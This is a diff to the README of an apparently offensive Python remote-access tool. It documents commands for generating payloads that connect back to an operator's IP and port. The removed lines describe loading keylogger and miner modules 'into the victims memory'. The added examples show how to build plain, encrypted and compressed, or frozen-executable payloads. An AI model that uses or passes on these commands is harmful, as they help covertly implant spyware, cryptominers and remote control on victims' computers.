@@ -23,4 +23,9 @@
 ### Module
 * Select one or more modules to remotely import at run-time<br><br>
 * The syntax is `python client.py YourIp YourPort module YourChoiceOfModule`<br><br>
-* A simple command to generate a payload that imports modules immediately would be `python client.py 192.168.1.1 8080 module keylogger miner` where our external ip address is 192.168.1.1, the port we wish to use is 8080, and we are importing the keylogger and miner modules into the victims memory on run-time
+
+### Examples
+* Generate a basic Python payload: `python client.py 192.168.1.1 8080` where our external IP address is 192.168.1.1, the port we wish to use is 8080
+* Generate an encrypted and compressed Python payload: `python client.py 192.168.1.1 8080 --encrypt --compress` where our external ip address is 192.168.1.1, the port we wish to use is 8080
+* Generate a binary executable payload: `python client.py 192.168.1.1 8080 --freeze` where our external ip address is 192.168.1.1, the port we wish to use is 8080.
+
